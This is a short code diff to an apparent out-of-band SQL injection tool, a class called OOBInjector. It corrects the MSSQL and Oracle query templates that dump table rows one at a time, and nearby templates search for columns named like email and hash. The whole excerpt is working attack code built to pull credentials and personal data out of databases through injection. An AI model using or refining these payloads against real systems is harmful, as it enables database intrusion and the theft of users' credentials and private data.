@@ -819,8 +819,8 @@ class OOBInjector:
                 "OR c.name LIKE '%email%' OR c.name LIKE '%hash%'))"
             ),
             "dump_row": (
-                "(SELECT TOP 1 CONCAT({col1},'|',{col2}) FROM {table} "
-                "ORDER BY (SELECT NULL) OFFSET {offset} ROWS)"
+                "(SELECT CONCAT({col1},'|',{col2}) FROM {table} "
+                "ORDER BY (SELECT NULL) OFFSET {offset} ROWS FETCH NEXT 1 ROWS ONLY)"
             ),
         },
         "postgresql": {
@@ -855,8 +855,8 @@ class OOBInjector:
                 "OR column_name LIKE '%EMAIL%' OR column_name LIKE '%HASH%'))"
             ),
             "dump_row": (
-                "(SELECT {col1}||'|'||{col2} FROM {table} "
-                "WHERE ROWNUM=1 OFFSET {offset})"
+                "(SELECT {col1}||'|'||{col2} FROM (SELECT {col1},{col2},ROWNUM rn FROM {table}) "
+                "WHERE rn={offset}+1)"
             ),
         },
     }
